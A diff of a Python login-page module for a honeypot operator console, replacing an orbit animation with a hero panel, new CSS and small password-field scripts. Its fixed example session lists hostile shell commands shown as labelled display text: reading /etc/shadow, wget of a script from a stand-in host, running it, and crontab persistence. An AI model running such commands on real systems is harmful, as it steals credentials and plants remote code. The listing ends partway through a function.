@@ -1,19 +1,16 @@
 """
 hydrasentinel/login_page.py — the sign-in, sign-out and no-account pages.
 
-PLAIN HTML, NOT DASH, on purpose. A Dash login page would need the session gate
-to let `/_dash-update-component` through so the form's callbacks could fire --
-and that endpoint is what serves every chart's data. The gate would have a hole
-in exactly the shape of the thing it protects. Hand-written HTML has no
-callbacks, so the gate stays closed around the whole Dash app.
+Plain server-rendered HTML, not a page of the web app, on purpose: the app is
+behind the session gate, and a login page that needed the app's own files or
+API calls would need holes in that gate. This page needs only /assets/.
 
-Colors are imported from hydrasentinel/theme.py rather than restated, so the login
-page cannot drift from the dashboard it fronts.
+Colours come from hydrasentinel/brand.py, shared with /docs.
 """
 from html import escape
 
-from hydrasentinel.theme import (CARD, CRITICAL, INK, INK_3, PAPER, SIDEBAR_BG,
-                           SIDEBAR_FG, Y_50, Y_300, Y_400, Y_500, Y_700)
+from hydrasentinel.brand import (CARD, CRITICAL, INK, INK_3, PAPER, SIDEBAR_FG,
+                                 Y_50, Y_300, Y_400, Y_500, Y_700)
 
 
 def _attr(value) -> str:
@@ -28,254 +25,313 @@ def _attr(value) -> str:
 
 _CSS = f"""
   *, *::before, *::after {{ box-sizing: border-box; }}
+  html {{ height: 100%; }}
+  body {{ min-height: 100%; }}
   body {{
-    margin: 0; min-height: 100vh; background: {PAPER}; color: {INK};
-    font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI',
-                 Roboto, Helvetica, Arial, sans-serif;
-    display: flex; overflow: hidden;
+    margin: 0; background: {PAPER}; color: {INK};
+    font: 15px/1.5 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+    display: grid; grid-template-columns: minmax(0, 1.15fr) minmax(420px, 1fr);
+    -webkit-font-smoothing: antialiased;
   }}
-  /* split screen: circle animation on the LEFT, sign-in form on the RIGHT */
-  /* NO separate panel background -- the whole page is one colour ({PAPER}) */
-  .left {{ flex: 1 1 46%; min-height: 100vh; position: relative;
-           overflow: hidden; display: flex;
-           align-items: center; justify-content: center; }}
-  .right {{ flex: 1 1 54%; min-height: 100vh; display: flex;
-            align-items: center; justify-content: center; padding: 32px; }}
-  @media (max-width: 860px) {{ .left {{ display: none; }} }}
+  .mono {{ font-family: 'JetBrains Mono', ui-monospace, 'SF Mono', Menlo, monospace; }}
+
+  /* ── the welcome side: dark, the dashboard's own rail colour ───────── */
+  .hero {{
+    position: relative; overflow: hidden; min-height: 100vh; color: #F4EEE2;
+    background: {INK}; display: flex; flex-direction: column;
+    padding: clamp(28px, 4vw, 56px);
+  }}
+  /* a dot grid that drifts, and one slow amber light: depth without imagery */
+  .hero::before {{
+    content: ''; position: absolute; inset: -40px;
+    background-image: radial-gradient(rgba(244,238,226,0.13) 1px, transparent 1.4px);
+    background-size: 26px 26px; animation: drift 40s linear infinite;
+    mask-image: radial-gradient(ellipse at 30% 45%, #000 20%, transparent 75%);
+  }}
+  .glow {{
+    position: absolute; width: 640px; height: 640px; left: -120px; top: 10%;
+    border-radius: 50%; filter: blur(60px); opacity: .32; pointer-events: none;
+    background: radial-gradient(circle, {Y_400} 0%, rgba(245,178,27,0) 65%);
+    animation: breathe 9s ease-in-out infinite;
+  }}
+  .hero > :not(.glow) {{ position: relative; }}
+  .hero-top {{ display: flex; align-items: center; gap: 12px; }}
+  .hero-top img {{ width: 36px; height: 36px; border-radius: 9px; background: {Y_400}; padding: 4px; }}
+  .hero-top b {{ font-size: 16px; letter-spacing: -0.01em; }}
+  .hero-top small {{ display: block; color: {SIDEBAR_FG}; font-size: 12px; }}
+
+  .hero-main {{ margin: auto 0; padding: 48px 0 32px; max-width: 640px; }}
+  .prompt {{ color: {Y_300}; font-size: 13px; letter-spacing: .02em; margin: 0 0 22px;
+             display: inline-flex; align-items: center; gap: 10px; }}
+  .prompt .dot {{ width: 8px; height: 8px; border-radius: 50%; background: #3DD68C;
+                  box-shadow: 0 0 0 0 rgba(61,214,140,.6); animation: ping 2.2s ease-out infinite; }}
+  .typed {{ display: inline-block; white-space: nowrap; padding-right: 3px;
+            border-right: 2px solid {Y_300}; clip-path: inset(0 100% 0 0);
+            animation: type 1.1s steps(var(--n), end) .2s forwards, caret .8s step-end infinite; }}
+  h1.welcome {{ margin: 0; font-weight: 800; line-height: 1.02; letter-spacing: -0.035em;
+                font-size: clamp(40px, 5.6vw, 76px); text-wrap: balance; }}
+  .welcome .w {{ display: inline-block; opacity: 0; filter: blur(14px);
+                 transform: translateY(26px) scale(.98);
+                 animation: reveal 1s cubic-bezier(.16,1,.3,1) forwards; }}
+  .welcome .brandword {{ color: {Y_400}; position: relative; }}
+  /* the underline draws itself once the word has landed */
+  .welcome .brandword::after {{
+    content: ''; position: absolute; left: 2px; right: 2px; bottom: -6px; height: 6px;
+    background: {Y_400}; border-radius: 3px; transform: scaleX(0); transform-origin: left;
+    animation: draw .9s cubic-bezier(.16,1,.3,1) 1.35s forwards;
+  }}
+  /* the name flares once as it lands, then settles to a low warm glow */
+  .welcome .brandword {{ animation: reveal 1s cubic-bezier(.16,1,.3,1) forwards,
+                                    flare 2.4s cubic-bezier(.16,1,.3,1) 1.2s forwards; }}
+  .lede {{ margin: 26px 0 0; max-width: 52ch; color: {SIDEBAR_FG}; font-size: 17px;
+           opacity: 0; animation: rise .8s cubic-bezier(.16,1,.3,1) 1.25s forwards; }}
+
+  /* an example session: what the console turns raw input into */
+  .session {{
+    margin-top: 38px; max-width: 560px; border: 2px solid rgba(244,238,226,.16);
+    border-radius: 14px; background: rgba(255,255,255,.03); overflow: hidden;
+    opacity: 0; animation: rise .8s cubic-bezier(.16,1,.3,1) 1.55s forwards;
+  }}
+  .session-h {{ display: flex; justify-content: space-between; align-items: center;
+                padding: 10px 16px; border-bottom: 1px solid rgba(244,238,226,.1);
+                font-size: 12px; color: {SIDEBAR_FG}; }}
+  .session-h .live {{ color: #3DD68C; display: inline-flex; gap: 7px; align-items: center; }}
+  .session-h .live::before {{ content: ''; width: 7px; height: 7px; border-radius: 50%; background: currentColor; }}
+  .line {{ display: grid; grid-template-columns: 1fr auto; gap: 16px; align-items: center;
+           padding: 9px 16px; font-size: 13px; opacity: 0; transform: translateX(-8px);
+           animation: line-in .5s cubic-bezier(.16,1,.3,1) forwards; }}
+  .line + .line {{ border-top: 1px dashed rgba(244,238,226,.07); }}
+  .line code {{ background: none; padding: 0; border-radius: 0; font-size: 13px; color: #F4EEE2; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }}
+  .line code::before {{ content: '$ '; color: {Y_400}; }}
+  .chip {{ font-size: 11px; font-weight: 650; padding: 3px 9px; border-radius: 999px; white-space: nowrap;
+           font-family: 'Inter', sans-serif; color: var(--c); background: color-mix(in srgb, var(--c) 16%, transparent); }}
+
+  .hero-foot {{ display: flex; flex-wrap: wrap; gap: 10px 28px; color: {SIDEBAR_FG}; font-size: 13px;
+                opacity: 0; animation: rise .8s cubic-bezier(.16,1,.3,1) 2s forwards; }}
+  .hero-foot span {{ display: inline-flex; align-items: center; gap: 8px; }}
+  .hero-foot svg {{ width: 16px; height: 16px; color: {Y_400}; }}
+
+  /* ── the form side ─────────────────────────────────────────────────── */
+  .side {{ display: flex; align-items: center; justify-content: center; padding: 40px 28px; }}
   .card {{
-    width: 100%; max-width: 460px; background: {CARD}; border-radius: 16px;
-    border: 1px solid rgba(23,21,18,0.08);
-    box-shadow: 0 1px 2px rgba(23,21,18,0.04), 0 16px 40px rgba(23,21,18,0.08);
-    padding: 44px 44px;
-    position: relative; z-index: 1;
+    width: 100%; max-width: 420px; background: {CARD}; border: 2px solid {INK};
+    border-radius: 16px; box-shadow: 6px 6px 0 {INK}; padding: 36px 34px 30px;
+    opacity: 0; animation: card-in .7s cubic-bezier(.16,1,.3,1) .35s forwards;
   }}
-  .brand {{ display: flex; align-items: center; gap: 10px; margin-bottom: 4px; }}
-  .brand img {{ width: 34px; height: 34px; }}
-  .brand h1 {{ font-size: 19px; margin: 0; letter-spacing: -0.01em; }}
-  .sub {{ color: {INK_3}; font-size: 13px; margin: 0 0 26px; }}
-  label {{
-    display: block; font-size: 11px; font-weight: 600; letter-spacing: 0.06em;
-    text-transform: uppercase; color: {INK_3}; margin-bottom: 6px;
-  }}
+  .card.shake {{ animation: card-in .01s forwards, shake .45s cubic-bezier(.36,.07,.19,.97) .1s; }}
+  .card h2 {{ margin: 0; font-size: 26px; letter-spacing: -0.02em; }}
+  .sub {{ color: {INK_3}; font-size: 14px; margin: 4px 0 24px; }}
+  .field {{ margin-bottom: 16px; }}
+  label {{ display: block; font-size: 13px; font-weight: 600; margin-bottom: 6px; }}
+  .control {{ position: relative; }}
   input[type=text], input[type=password] {{
-    width: 100%; padding: 10px 12px; font-size: 14px; color: {INK};
-    background: {PAPER}; border: 1px solid rgba(23,21,18,0.14);
-    border-radius: 8px; margin-bottom: 16px; font-family: inherit;
-    transition: border-color .15s ease, box-shadow .15s ease;
+    width: 100%; height: 46px; padding: 0 14px; font: inherit; font-size: 15px; color: {INK};
+    background: {PAPER}; border: 2px solid {INK}; border-radius: 10px;
+    transition: box-shadow .15s ease, background .15s ease;
   }}
-  input:focus {{
-    outline: none; border-color: {Y_400};
-    box-shadow: 0 0 0 3px rgba(245,178,27,0.22);
+  input::placeholder {{ color: #8A8375; }}
+  input:hover {{ background: #fff; }}
+  input:focus {{ outline: none; background: #fff; box-shadow: 0 0 0 4px rgba(245,178,27,.45); }}
+  input[readonly] {{ background: {Y_50}; color: {INK_3}; }}
+  .control input[type=password], .control input.pw {{ padding-right: 64px; }}
+  .reveal {{
+    position: absolute; right: 7px; top: 7px; height: 32px; padding: 0 10px; border: 0;
+    border-radius: 7px; background: transparent; color: {INK_3}; font: 600 12px 'Inter', sans-serif;
+    cursor: pointer;
   }}
-  button {{
-    width: 100%; padding: 11px 14px; font-size: 14px; font-weight: 600;
-    font-family: inherit; color: {INK}; background: {Y_400};
-    border: 1px solid {Y_500}; border-radius: 8px; cursor: pointer;
-    transition: background .15s ease;
+  .reveal:hover {{ background: rgba(23,21,18,.06); color: {INK}; }}
+  .reveal:focus-visible {{ outline: 2px solid {Y_500}; }}
+  .caps {{ display: none; margin-top: 6px; font-size: 12px; color: {Y_700}; font-weight: 600; }}
+  .caps.on {{ display: block; }}
+  button.go {{
+    width: 100%; height: 48px; margin-top: 6px; font: 700 15px 'Inter', sans-serif; color: {INK};
+    background: {Y_400}; border: 2px solid {INK}; border-radius: 10px; cursor: pointer;
+    box-shadow: 3px 3px 0 {INK}; display: inline-flex; align-items: center; justify-content: center; gap: 10px;
+    transition: transform .12s ease, box-shadow .12s ease, background .15s ease;
   }}
-  button:hover {{ background: {Y_500}; }}
+  button.go:hover {{ background: {Y_300}; transform: translate(-1px, -1px); box-shadow: 4px 4px 0 {INK}; }}
+  button.go:active {{ transform: translate(3px, 3px); box-shadow: 0 0 0 {INK}; }}
+  button.go:focus-visible {{ outline: 3px solid {Y_500}; outline-offset: 3px; }}
+  button.go .arrow {{ transition: transform .2s cubic-bezier(.16,1,.3,1); }}
+  button.go:hover .arrow {{ transform: translateX(4px); }}
+  button.go[disabled] {{ cursor: progress; background: {Y_300}; }}
+  button.go .spin {{ display: none; width: 16px; height: 16px; border-radius: 50%;
+                     border: 2px solid {INK}; border-right-color: transparent; animation: spin .7s linear infinite; }}
+  button.go[disabled] .spin {{ display: inline-block; }}
+  button.go[disabled] .arrow {{ display: none; }}
   button.plain {{
-    background: transparent; border-color: rgba(23,21,18,0.16); color: {INK_3};
-    margin-top: 10px; font-weight: 500;
+    width: 100%; height: 44px; margin-top: 10px; font: 600 14px 'Inter', sans-serif; color: {INK};
+    background: transparent; border: 2px solid {INK}; border-radius: 10px; cursor: pointer;
   }}
-  button.plain:hover {{ background: rgba(23,21,18,0.04); }}
+  button.plain:hover {{ background: {Y_50}; }}
   .err {{
-    background: rgba(217,45,32,0.07); border: 1px solid rgba(217,45,32,0.25);
-    color: {CRITICAL}; border-radius: 8px; padding: 9px 12px; font-size: 13px;
-    margin-bottom: 18px;
+    display: flex; gap: 10px; align-items: flex-start; background: #FDECEA; color: #A3190F;
+    border: 2px solid {CRITICAL}; border-radius: 10px; padding: 10px 12px; font-size: 14px;
+    font-weight: 550; margin-bottom: 18px;
   }}
-  .note {{ color: {INK_3}; font-size: 12px; margin-top: 18px; line-height: 1.55; }}
-  code {{
-    background: {SIDEBAR_BG}; color: {SIDEBAR_FG}; border-radius: 5px;
-    padding: 2px 6px; font-size: 12px;
-    font-family: 'SF Mono', ui-monospace, Menlo, Consolas, monospace;
-  }}
+  .err::before {{ content: '!'; flex: none; width: 20px; height: 20px; border-radius: 50%;
+                  background: {CRITICAL}; color: #fff; display: grid; place-items: center;
+                  font-weight: 800; font-size: 13px; }}
+  .note {{ color: {INK_3}; font-size: 13px; margin-top: 16px; line-height: 1.55; }}
+  .secure {{ display: flex; align-items: center; gap: 8px; margin-top: 22px; padding-top: 18px;
+             border-top: 1px solid rgba(23,21,18,.1); color: {INK_3}; font-size: 12.5px; }}
+  .secure svg {{ width: 15px; height: 15px; flex: none; }}
+  code {{ background: {INK}; color: #F4EEE2; border-radius: 6px; padding: 3px 7px; font-size: 13px;
+          font-family: 'JetBrains Mono', ui-monospace, Menlo, monospace; }}
   a {{ color: {Y_700}; }}
 
-  /* --- motion. `pop` uses the overshoot easing straight from the PSU site's
-     own CSS (cubic-bezier(.34,1.56,.64,1)) -- that bounce past 1.0 is the
-     "cartoon" pop. pulse-ring is the PSU radar ring, verbatim. --- */
-  @keyframes rise       {{ 0%  {{ opacity: 0; transform: translateY(10px); }} }}
-  @keyframes pop        {{ 0%  {{ opacity: 0; transform: scale(.3); }}
-                           100% {{ opacity: 1; transform: scale(1); }} }}
-  @keyframes bob        {{ 50% {{ transform: translateY(-9px); }} }}
-  @keyframes hero-spin  {{ to  {{ transform: rotate(1turn); }} }}
-  @keyframes orbit-rev  {{ to  {{ transform: rotate(-1turn); }} }}
-  @keyframes pulse-ring {{ to  {{ opacity: 0; transform: scale(2.6); }} }}
-  @keyframes twinkle    {{ 0%, 100% {{ opacity: 1; }}
-                           50% {{ opacity: .5; transform: scale(.5); }} }}
-  @keyframes fade       {{ from {{ opacity: 0; }} }}
-  @keyframes underline-in {{ to {{ background-size: 100% 100%; }} }}
+  @keyframes drift   {{ to {{ transform: translate(26px, 26px); }} }}
+  @keyframes breathe {{ 50% {{ transform: translate(60px, -30px) scale(1.12); opacity: .42; }} }}
+  @keyframes ping    {{ 70%, 100% {{ box-shadow: 0 0 0 10px rgba(61,214,140,0); }} }}
+  @keyframes type    {{ to {{ clip-path: inset(0 0 0 0); }} }}
+  @keyframes caret   {{ 50% {{ border-color: transparent; }} }}
+  @keyframes reveal  {{ to {{ opacity: 1; filter: blur(0); transform: none; }} }}
+  @keyframes draw    {{ to {{ transform: scaleX(1); }} }}
+  @keyframes flare   {{ 0% {{ text-shadow: 0 0 0 rgba(245,178,27,0); }} 30% {{ text-shadow: 0 0 42px rgba(245,178,27,.75); }}
+                        100% {{ text-shadow: 0 0 22px rgba(245,178,27,.28); }} }}
+  @keyframes rise    {{ from {{ opacity: 0; transform: translateY(12px); }} to {{ opacity: 1; transform: none; }} }}
+  @keyframes line-in {{ to {{ opacity: 1; transform: none; }} }}
+  @keyframes card-in {{ from {{ opacity: 0; transform: translateY(18px); }} to {{ opacity: 1; transform: none; }} }}
+  @keyframes shake   {{ 20%, 60% {{ transform: translateX(-8px); }} 40%, 80% {{ transform: translateX(8px); }} }}
+  @keyframes spin    {{ to {{ transform: rotate(1turn); }} }}
 
-  /* the LEFT stage: concentric dashed orbits + circular MITRE/IOC nodes
-     that pop in with a bounce, then gently bob. No gradients. */
-  .stage {{ position: relative; width: 520px; height: 520px; max-width: 88vw;
-            animation: fade .7s ease-out both; }}
-  .orbit {{ position: absolute; top: 50%; left: 50%; border-radius: 50%;
-            transform: translate(-50%, -50%);
-            border: 1px dashed rgba(245,178,27,0.22); }}
-  .orbit.o1 {{ width: 520px; height: 520px;
-               animation: hero-spin 60s linear infinite; }}
-  .orbit.o2 {{ width: 360px; height: 360px; border-color: rgba(245,178,27,0.14);
-               animation: hero-spin 42s linear infinite reverse; }}
-
-  /* each node rides a .sat that revolves around the centre; .ncontent
-     counter-rotates so the label stays upright. All one colour. The inline
-     rotate() on .sat is the resting position when motion is reduced. */
-  /* small, quiet satellites -- they support the hero, they don't compete */
-  .sat {{ position: absolute; top: 50%; left: 50%; width: 380px; height: 380px;
-          margin: -190px; border-radius: 50%;
-          animation: hero-spin 30s linear infinite; }}
-  .node {{ position: absolute; top: -34px; left: 50%; margin-left: -34px;
-           width: 68px; height: 68px; border-radius: 50%; display: grid;
-           place-items: center; text-align: center; line-height: 1.1;
-           color: {INK}; opacity: 0; background: {CARD};
-           border: 1.5px solid rgba(245,178,27,0.55);
-           box-shadow: 0 6px 16px rgba(23,21,18,0.08);
-           animation: pop .55s cubic-bezier(.34,1.56,.64,1) var(--delay,0s) forwards; }}
-  .ncontent {{ animation: orbit-rev 30s linear infinite; }}
-  .node .tag {{ font-family: 'SF Mono', ui-monospace, Menlo, Consolas, monospace;
-                font-weight: 700; color: {Y_500}; font-size: 11px; }}
-  .node small {{ color: {INK_3}; font-size: 8px;
-                 letter-spacing: .03em; text-transform: uppercase; }}
-
-  /* THE main character: a big HydraPoT badge, with a radar pulse-ring */
-  .core {{ position: absolute; top: 50%; left: 50%; width: 248px; height: 248px;
-           margin: -124px; border-radius: 50%; display: flex;
-           flex-direction: column; align-items: center; justify-content: center;
-           gap: 10px; text-align: center; background: {Y_400};
-           color: {INK}; z-index: 2; opacity: 0;
-           box-shadow: 0 26px 64px -16px rgba(245,178,27,0.75),
-                       0 12px 30px rgba(23,21,18,0.18);
-           animation: pop .7s cubic-bezier(.34,1.56,.64,1) .05s forwards; }}
-  .core img {{ width: 76px; height: 76px; display: block; }}
-  .core b {{ font-size: 26px; letter-spacing: -0.02em; line-height: 1;
-             display: block; }}
-  .core span {{ font-size: 10px; letter-spacing: .18em; text-transform: uppercase;
-                color: {INK}; opacity: .6; line-height: 1; }}
-  .core::after {{ content: ''; position: absolute; inset: 0; border-radius: 50%;
-                  border: 2px solid rgba(245,178,27,0.55);
-                  animation: pulse-ring 2.6s cubic-bezier(.16,1,.3,1) 1s infinite; }}
-
-  /* cartoon dashboard-feature icons that circle the hero. .orb spins the
-     ring; .bubble counter-spins (same pace) so the icon stays upright. */
-  .orb {{ position: absolute; top: 50%; left: 50%; border-radius: 50%;
-          animation-timing-function: linear; animation-iteration-count: infinite; }}
-  .bubble {{ position: absolute; top: 0; left: 50%; width: 50px; height: 50px;
-             margin: -25px 0 0 -25px; border-radius: 50%; display: grid;
-             place-items: center; background: var(--c, {CARD});
-             color: var(--ink, {INK});
-             border: 1px solid rgba(23,21,18,0.06);
-             box-shadow: 0 10px 22px rgba(23,21,18,0.16);
-             animation-timing-function: linear; animation-iteration-count: infinite; }}
-  .bubble svg {{ width: 25px; height: 25px; display: block;
-                 animation: bob 3s ease-in-out infinite; }}
-
-  .stage-cap {{ position: absolute; bottom: 44px; left: 0; right: 0;
-                text-align: center; color: {INK_3}; font-size: 13px;
-                opacity: 0; animation: rise .6s cubic-bezier(.16,1,.3,1) 1.1s both; }}
-  .stage-cap b {{ color: {INK}; display: inline-block;
-                  background-image: linear-gradient(transparent 70%,
-                    rgba(245,178,27,0.5) 70% 92%, transparent 92%);
-                  background-repeat: no-repeat; background-size: 0 100%;
-                  animation: underline-in .9s cubic-bezier(.16,1,.3,1) 1.5s forwards; }}
-
-  /* the sign-in card's own staggered entrance (right side) */
-  .card > * {{ animation: rise .5s cubic-bezier(.16,1,.3,1) both;
-               animation-delay: var(--delay, 0s); }}
-  .brand {{ --delay: .05s; }}
-  .sub   {{ --delay: .12s; }}
-  form   {{ --delay: .19s; }}
-  .err   {{ --delay: .14s; }}
-  .note  {{ --delay: .26s; }}
-
-  button {{ transition: background .15s ease, transform .2s ease; }}
-  button:hover {{ transform: translateY(-1px); }}
-
-  @media (prefers-reduced-motion: reduce) {{
-    *, *::before, *::after {{
-      animation-duration: 1ms !important; animation-iteration-count: 1 !important;
-    }}
-    .orbit, .core::after {{ animation: none; }}
+  @media (max-width: 960px) {{
+    body {{ grid-template-columns: 1fr; }}
+    .hero {{ min-height: auto; }}
+    .hero-main {{ padding: 28px 0 8px; }}
+    .session, .hero-foot {{ display: none; }}
   }}
+  /* Reduced motion: everything is simply there. */
+  @media (prefers-reduced-motion: reduce) {{
+    *, *::before, *::after {{ animation: none !important; transition: none !important; }}
+    .welcome .w, .lede, .session, .line, .hero-foot, .card {{ opacity: 1; filter: none; transform: none; }}
+    .typed {{ clip-path: none; border: 0; }}
+    .welcome .brandword::after {{ transform: none; }}
+  }}
+"""
+
+_FONTS = ("<link rel=preconnect href='https://fonts.googleapis.com'>"
+          "<link rel=preconnect href='https://fonts.gstatic.com' crossorigin>"
+          "<link rel=stylesheet href='https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800"
+          "&family=JetBrains+Mono:wght@400;600&display=swap'>")
+
+# Show/hide password, Caps Lock warning, a busy button on submit, and a shake
+# when the page comes back with an error. No framework: this page must load
+# with nothing but itself.
+_JS = """
+document.querySelectorAll('.reveal').forEach(function (b) {
+  b.addEventListener('click', function () {
+    var i = document.getElementById(b.dataset.for);
+    var show = i.type === 'password';
+    i.type = show ? 'text' : 'password'; i.classList.add('pw');
+    b.textContent = show ? 'Hide' : 'Show';
+    b.setAttribute('aria-pressed', show ? 'true' : 'false'); i.focus();
+  });
+});
+document.querySelectorAll('input[type=password]').forEach(function (i) {
+  var c = document.getElementById(i.id + '-caps');
+  if (!c) return;
+  function check(e) { c.classList.toggle('on', !!(e.getModifierState && e.getModifierState('CapsLock'))); }
+  i.addEventListener('keydown', check); i.addEventListener('keyup', check);
+  i.addEventListener('blur', function () { c.classList.remove('on'); });
+});
+document.querySelectorAll('form[data-busy]').forEach(function (f) {
+  f.addEventListener('submit', function () {
+    var b = f.querySelector('button.go');
+    if (b) { b.disabled = true; b.querySelector('.label').textContent = f.dataset.busy; }
+  });
+});
+var card = document.querySelector('.card');
+if (card && card.querySelector('.err') && !matchMedia('(prefers-reduced-motion: reduce)').matches) {
+  card.classList.add('shake');
+}
 """
 
 
 def _page(title: str, body: str) -> str:
     return (f"<!doctype html><html lang=en><head><meta charset=utf-8>"
             f"<meta name=viewport content='width=device-width,initial-scale=1'>"
-            f"<title>{title} · HydraPoT</title>"
-            f"<link rel=icon href='/assets/favicon.ico'>"
+            f"<meta name=color-scheme content=light>"
+            f"<title>{title} · HydraSentinel</title>"
+            f"<link rel=icon href='/assets/favicon.ico'>{_FONTS}"
             f"<style>{_CSS}</style></head><body>"
-            f"<aside class=left>{_STAGE}</aside>"
-            f"<div class=right><div class=card>{body}</div></div>"
+            f"{_HERO}"
+            f"<main class=side><div class=card>{body}</div></main>"
+            f"<script>{_JS}</script>"
             f"</body></html>")
 
 
-_BRAND = ("<div class=brand><img src='/assets/hydrapot_logo.png' alt=''>"
-          "<h1>HydraPoT</h1></div>")
-
-
 def _ico(inner: str) -> str:
-    """Wrap hand-drawn SVG path(s) in a consistent cartoon icon: rounded,
-    2px stroke, inheriting the bubble's colour via currentColor."""
-    return ("<svg viewBox='0 0 24 24' fill='none' stroke='currentColor' "
-            "stroke-width='2' stroke-linecap='round' stroke-linejoin='round'>"
-            f"{inner}</svg>")
+    return ("<svg viewBox='0 0 24 24' fill='none' stroke='currentColor' stroke-width='2' "
+            f"stroke-linecap='round' stroke-linejoin='round' aria-hidden=true>{inner}</svg>")
 
 
-# Six dashboard features, each drawn by hand (no icon font, no emoji).
-ICON_THREATS   = _ico("<path d='M12 3l7 3v5c0 4.2-2.9 7.4-7 9"
-                      "-4.1-1.6-7-4.8-7-9V6z'/><path d='M9 12l2 2 4-4'/>")
-ICON_ANALYTICS = _ico("<path d='M4 20h16'/>"
-                      "<rect x='6' y='11' width='3' height='6' rx='1'/>"
-                      "<rect x='11' y='6' width='3' height='11' rx='1'/>"
-                      "<rect x='16' y='13' width='3' height='4' rx='1'/>")
-ICON_SESSIONS  = _ico("<rect x='3' y='4' width='18' height='13' rx='2'/>"
-                      "<path d='M8 20h8'/><path d='M12 17v3'/>"
-                      "<path d='M7 9l2.4 2L7 13'/><path d='M12.5 13H15'/>")
-ICON_GEOIP     = _ico("<circle cx='12' cy='12' r='9'/><path d='M3 12h18'/>"
-                      "<path d='M12 3c2.8 2.6 2.8 15 0 18'/>"
-                      "<path d='M12 3c-2.8 2.6-2.8 15 0 18'/>")
-ICON_CREDS     = _ico("<rect x='5' y='10' width='14' height='10' rx='2'/>"
-                      "<path d='M8 10V7a4 4 0 0 1 8 0v3'/>"
-                      "<circle cx='12' cy='15' r='1.4'/>")
-ICON_ALERTS    = _ico("<path d='M6 9a6 6 0 0 1 12 0c0 5 2 6 2 6H4s2-1 2-6'/>"
-                      "<path d='M10 20a2 2 0 0 0 4 0'/>")
+ICON_LOCK   = _ico("<rect x='5' y='10' width='14' height='10' rx='2'/><path d='M8 10V7a4 4 0 0 1 8 0v3'/>")
+ICON_TERM   = _ico("<rect x='3' y='4' width='18' height='14' rx='2'/><path d='M7 9l3 2.5L7 14'/><path d='M12.5 14H16'/>")
+ICON_TARGET = _ico("<circle cx='12' cy='12' r='8'/><circle cx='12' cy='12' r='3.5'/><path d='M12 2v3M12 19v3M2 12h3M19 12h3'/>")
+ICON_BOLT   = _ico("<path d='M13 3L5 13.5h6L10 21l8-10.5h-6z'/>")
+
+# An illustrative session, fixed text. This page is unauthenticated, so it
+# must never show anything read from the capture.
+_EXAMPLE = (
+    ("uname -a", "Discovery", "#7AA2FF"),
+    ("cat /etc/shadow", "Credential Access", "#F472B6"),
+    ("wget http://203.0.113.7/x.sh -O /tmp/x", "Command and Control", "#FB923C"),
+    ("chmod +x /tmp/x && /tmp/x", "Execution", "#A78BFA"),
+    ("crontab -l; echo '@reboot /tmp/x' | crontab -", "Persistence", "#F5B21B"),
+)
 
 
-def _orb(icon: str, bg: str, ink: str, orbit: int, spd: str, delay: str,
-         rev: bool) -> str:
-    """One hand-drawn dashboard icon circling the hero. `orbit` is the ring
-    diameter, `spd`/`delay` set pace and starting angle, `rev` flips the
-    direction. The bubble counter-spins at the same pace to stay upright."""
-    half = orbit / 2
-    name = "orbit-rev" if rev else "hero-spin"
-    counter = "hero-spin" if rev else "orbit-rev"
-    return (f"<span class=orb style='width:{orbit}px;height:{orbit}px;"
-            f"margin:-{half}px;animation-name:{name};animation-duration:{spd};"
-            f"animation-delay:{delay}'>"
-            f"<span class=bubble style='--c:{bg};--ink:{ink};"
-            f"animation-name:{counter};animation-duration:{spd};"
-            f"animation-delay:{delay}'>{icon}</span></span>")
+_PROMPT = "sensor armed · recording sessions"
 
 
-# The left stage. Static, illustrative MITRE/IOC labels -- this runs on the
-# UNAUTHENTICATED login page, so it must never touch the real capture DB.
-# Four nodes, one colour, evenly spaced and revolving around the centre.
-_STAGE = (
-    "<div class=stage>"
-    "<div class='orbit o1'></div><div class='orbit o2'></div>"
-    "<div class=core><img src='/assets/hydrapot_logo.png' alt=''>"
-    "<b>HydraPoT</b><span>Operator console</span></div>"
-    + _orb(ICON_THREATS,   "#ffe3df", "#e5484d", 300, "17s", "0s",   False)
-    + _orb(ICON_ANALYTICS, "#ece2ff", "#8b5cf6", 340, "23s", "-5s",  True)
-    + _orb(ICON_SESSIONS,  "#dcf5e4", "#16a34a", 300, "20s", "-9s",  False)
-    + _orb(ICON_GEOIP,     "#dbe9ff", "#2f6bff", 360, "26s", "-3s",  True)
-    + _orb(ICON_CREDS,     "#fbefc9", "#c98a00", 330, "19s", "-13s", False)
-    + _orb(ICON_ALERTS,    "#ffe0ef", "#e0529c", 360, "29s", "-7s",  True)
-    + "<div class=stage-cap>Every session mapped to <b>MITRE ATT&CK</b></div>"
-    + "</div>")
+def _hero() -> str:
+    words = ("Welcome", "to")
+    w = "".join(f"<span class=w style='animation-delay:{0.25 + i * 0.14:.2f}s'>{x}</span> "
+                for i, x in enumerate(words))
+    w += ("<br><span class='w brandword' style='animation-delay:.6s'>HydraSentinel"
+          "</span>")
+    lines = "".join(
+        f"<div class=line style='animation-delay:{1.9 + i * 0.45:.2f}s'><code class=mono>{escape(cmd)}</code>"
+        f"<span class=chip style='--c:{c}'>{escape(t)}</span></div>"
+        for i, (cmd, t, c) in enumerate(_EXAMPLE))
+    return (
+        "<aside class=hero aria-label='HydraSentinel'><div class=glow aria-hidden=true></div>"
+        "<div class=hero-top><img src='/assets/hydrapot_logo.png' alt=''>"
+        "<div><b>HydraSentinel</b><small>HydraPoT operator console</small></div></div>"
+        "<div class=hero-main>"
+        f"<p class='prompt mono'><span class=dot></span><span class=typed style='--n:{len(_PROMPT)}'>{_PROMPT}</span></p>"
+        f"<h1 class=welcome>{w}</h1>"
+        "<p class=lede>Every command an attacker types on your honeypot, mapped to MITRE ATT&amp;CK "
+        "and ranked by what needs you first.</p>"
+        "<div class=session aria-hidden=true><div class=session-h><span class=mono>example session · 203.0.113.7</span>"
+        f"<span class=live>tagging</span></div>{lines}</div>"
+        "</div>"
+        "<div class=hero-foot>"
+        f"<span>{ICON_TERM}Every keystroke recorded</span>"
+        f"<span>{ICON_TARGET}Mapped to ATT&amp;CK</span>"
+        f"<span>{ICON_BOLT}Streamed live</span>"
+        "</div></aside>")
+
+
+_HERO = _hero()
+
+_SECURE = (f"<div class=secure>{ICON_LOCK}<span>Authorised operators only. Repeated failed "
+           "sign-ins lock this address out.</span></div>")
+
+
+def _password(field_id: str, name: str, autocomplete: str, label: str, **extra) -> str:
+    attrs = " ".join(f"{k}" for k, v in extra.items() if v)
